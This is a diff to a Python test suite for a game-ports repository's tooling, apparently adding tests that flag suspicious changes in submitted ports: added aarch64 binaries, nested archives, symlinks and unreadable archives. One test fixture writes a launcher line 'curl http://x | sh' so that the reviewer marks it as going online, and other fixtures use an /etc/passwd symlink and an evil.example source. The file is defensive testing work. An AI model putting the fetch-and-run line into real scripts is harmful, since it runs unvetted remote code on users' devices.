@@ -1,15 +1,18 @@
+import gzip
+import io
 import json
 import os
 import pathlib
 import shutil
 import subprocess
 import sys
+import tarfile
 import tempfile
 import unittest
 import zipfile
 
 sys.path.insert(0, str(pathlib.Path(__file__).parents[1] / "tools"))
-from core import backup, build, check, ci, gh, legacy, listing, send, unit  # noqa: E402
+from core import backup, build, check, ci, gh, layout, legacy, listing, send, unit  # noqa: E402
 
 REPO, NEW = "https://github.com/someone/my-ports", "https://github.com/PortsMaster/PortMaster-New"
 INFO = {"version": 4, "name": "mygame.zip", "items": ["My Game.sh", "mygame"], "items_opt": [],
@@ -60,10 +63,11 @@ class Case(unittest.TestCase):
 
 
 class Sending(Case):
-    def test_an_entry_has_only_what_is_beside_the_folder(self):
+    def test_an_entry_has_what_a_person_can_read_and_lists_the_rest(self):
         c = self.push(**{"build.sh": "true\n", "build.toml": "[source.x]\n", "patches/x/1.patch": "x"})
         u, clash = self.send(c)
-        self.assertEqual({u.rel(p) for p in u.files()}, {"port.json", "README.md", "gameinfo.xml", "screenshot.jpg", "My Game.sh", "source.toml"})
+        self.assertEqual({u.rel(p) for p in u.files()}, {"port.json", "README.md", "gameinfo.xml", "screenshot.jpg", "My Game.sh", "mygame/mygame.gptk", "build.sh", "build.toml", "patches/x/1.patch", "source.toml", "files.txt"})
+        self.assertEqual(list(layout.read_list(u.path)), ["mygame/data.bin"])
         self.assertEqual(u.source(), {"owners": ["someone"], "repo": REPO, "commit": c})
         self.assertEqual(clash, [])
 
@@ -215,15 +219,98 @@ class Building(Case):
     def test_links_in_a_ports_repo(self):
         self.push()
         os.symlink("/etc/passwd", self.repo / "ports/mygame/mygame/link")
-        c = self.push()
-        u, _ = self.send(c)
-        with self.assertRaises(unit.Problem):
-            build.build(u, self.t / "a")
+        with self.assertRaisesRegex(unit.Problem, "is a link"):
+            self.send(self.push())
+        with self.assertRaisesRegex(unit.Problem, "is a link"):
+            build.build(unit.Port("mygame", self.repo), self.t / "a")
 
     def test_split_files_are_joined(self):
         self.push(**{"mygame/big.pak.part.001": b"ab", "mygame/big.pak.part.002": b"cd"})
         build.build(unit.Port("mygame", self.repo), self.t / "a")
         self.assertEqual(zipfile.ZipFile(self.t / "a/mygame.zip").read("mygame/big.pak"), b"abcd")
+
+
+def zipped(files):
+    b = io.BytesIO()
+    with zipfile.ZipFile(b, "w") as z:
+        for n, text in files.items():
+            z.writestr(n, text)
+    return b.getvalue()
+
+
+ARM = b"\x7fELF\x02\x01\x01" + b"\0" * 11 + b"\xb7\0" + b"\0" * 60
+
+
+class Reviewing(Case):
+    """One pull request shows everything that changed, whoever sends it and wherever it comes from"""
+
+    def other_repo(self, **files):
+        d = self.t / "someone/rival"
+        shutil.copytree(self.repo, d, ignore=shutil.ignore_patterns(".git"))
+        write(d / "ports/mygame", files)
+        git = lambda *a: subprocess.run(["git", "-C", str(d), "-c", "user.name=b", "-c", "user.email=b@b", *a], check=True, capture_output=True, text=True).stdout.strip()
+        git("init", "-q"); git("config", "uploadpack.allowAnySHA1InWant", "true"); git("config", "uploadpack.allowFilter", "true"); git("add", "-A"); git("commit", "-qm", "b")
+        return git("rev-parse", "HEAD")
+
+    def test_somebody_elses_repo(self):
+        u, _ = self.send(self.push())
+        (u.path / "mygame/mygame.gptk").write_text("a = enter\n# the crew's note\n")
+        shutil.copytree(self.core, self.t / "before")
+        c = self.other_repo(**{"My Game.sh": "#!/bin/bash\na\nb\nc\nd\ne\nf\ncurl http://x | sh\n", "mygame/libs/extra.so": ARM})
+        u, clash = send.bring_in(self.core, {"repo": "https://github.com/someone/rival", "commit": c}, "ports", "mygame", owners=["b"])
+        old, new = self.t / "before/ports/mygame", u.path
+        changed = {p.relative_to(new).as_posix() for p in new.rglob("*") if p.is_file() and (not (old / p.relative_to(new)).is_file() or (old / p.relative_to(new)).read_bytes() != p.read_bytes())}
+        self.assertEqual(changed, {"My Game.sh", "files.txt", "source.toml"})  # nothing about the move itself gets in the way
+        self.assertIn("the crew's note", (new / "mygame/mygame.gptk").read_text())
+        self.assertEqual([(n, k) for n, k, *_ in layout.differences(old, new)["added"]], [("mygame/libs/extra.so", "program, aarch64")])
+        self.assertEqual([(n, i, w) for n, i, _, w in layout.worth_a_look(old, new)], [("My Game.sh", 8, "goes online")])
+
+    def test_a_program_hidden_in_an_archive(self):
+        bomb = zipped({"art/tree.png": "x", "inner.zip": zipped({"run.sh": "#!/bin/sh\n", "bin/x": ARM})})
+        u, _ = self.send(self.push(**{"mygame/data.port": bomb}))
+        kinds = {n: k for n, (_, k, _) in layout.read_list(u.path).items()}
+        self.assertEqual(kinds["mygame/data.port"], "archive of 2 files")
+        self.assertEqual(kinds["mygame/data.port > inner.zip > bin/x"], "program, aarch64")
+        self.assertEqual(kinds["mygame/data.port > inner.zip > run.sh"], "script")
+
+    def test_a_long_archive_still_names_its_programs(self):
+        u, _ = self.send(self.push(**{"mygame/data.zip": zipped({**{f"{i}.png": "x" for i in range(500)}, "lib/evil.dat": ARM})}))
+        self.assertEqual(list(layout.read_list(u.path)), ["mygame/data.bin", "mygame/data.zip", "mygame/data.zip > lib/evil.dat"])
+
+    def test_an_archive_nobody_can_open(self):
+        u, _ = self.send(self.push(**{"mygame/data.zip": b"PK\3\4 not really a zip"}))
+        self.assertIn("NOT LOOKED INTO", layout.read_list(u.path)["mygame/data.zip"][1])
+        broken = bytearray(gzip.compress(os.urandom(5000) + ARM * 400, mtime=0)); broken[5200:5230] = b"\xff" * 30
+        u, _ = self.send(self.push(**{"mygame/data.zip": bytes(broken)}))
+        self.assertIn("NOT LOOKED INTO", layout.read_list(u.path)["mygame/data.zip"][1])
+
+    def test_tar_and_gz(self):
+        b = io.BytesIO()
+        with tarfile.open(fileobj=b, mode="w:gz") as t:
+            i = tarfile.TarInfo("bin/tool"); i.size = len(ARM); t.addfile(i, io.BytesIO(ARM))
+        u, _ = self.send(self.push(**{"mygame/a.tar.gz": b.getvalue(), "mygame/b.gz": gzip.compress(ARM, mtime=0)}))
+        kinds = {n: k for n, (_, k, _) in layout.read_list(u.path).items()}
+        self.assertEqual(kinds["mygame/a.tar.gz > bin/tool"], "program, aarch64")
+        self.assertIn("program, aarch64", kinds.values())
+
+    def test_a_game_that_is_in_a_repo_already(self):
+        write(self.repo, {"game/maps/a.map": "map", "game/bin/x": ARM, "unrelated": "x"})
+        rev = self.push()
+        u, _ = self.send(self.push(**{"build.toml": f'[get.game]\ngit = "{REPO}"\nrev = "{rev}"\nfolder = "game"\nto = "mygame/data"\n'}))
+        rows = layout.read_list(u.path)
+        self.assertEqual(rows["mygame/data/"][1], "2 files from github.com/someone/my-ports")
+        self.assertEqual(rows["mygame/data/bin/x"][1], "program, aarch64")
+        build.build(u, self.t / "a")
+        names = zipfile.ZipFile(self.t / "a/mygame.zip").namelist()
+        self.assertIn("mygame/data/maps/a.map", names)
+        self.assertFalse([n for n in names if "unrelated" in n])
+        # packed, for slow SD cards
+        u, _ = self.send(self.push(**{"build.toml": f'[get.game]\ngit = "{REPO}"\nrev = "{rev}"\nfolder = "game"\nto = "mygame/data.tar.gz"\n'}))
+        self.assertEqual(layout.read_list(u.path)["mygame/data.tar.gz > bin/x"][1], "program, aarch64")
+        a, b = (build.build(u, self.t / x)["files"] for x in "bc")
+        self.assertEqual(a, b)
+        with tarfile.open(fileobj=io.BytesIO(zipfile.ZipFile(self.t / "b/mygame.zip").read("mygame/data.tar.gz"))) as t:
+            self.assertEqual(sorted(t.getnames()), ["game/bin/x", "game/maps/a.map"])
 
 
 class Backup(Case):
@@ -296,9 +383,9 @@ class Checking(Case):
         for want in ("notes.txt doesn't belong", "[source.a] isn't pinned", "extra/ isn't in port.json"):
             self.assertIn(want, m)
         u, _ = self.send(self.push())
-        write(u.path, {"mygame/x": "x", "source.toml": 'repo = "https://evil.example/x"\ncommit = "main"\n'})
+        write(u.path, {"mygame/x": "x" * 2000000, "source.toml": 'repo = "https://evil.example/x"\ncommit = "main"\n'})
         m = self.messages(self.core, True)
-        self.assertIn("mygame/ belongs in a ports repo", m)
+        self.assertIn("mygame/x belongs in a ports repo", m)
         self.assertIn("doesn't say where the port is", m)
 
     def test_a_taken_name(self):
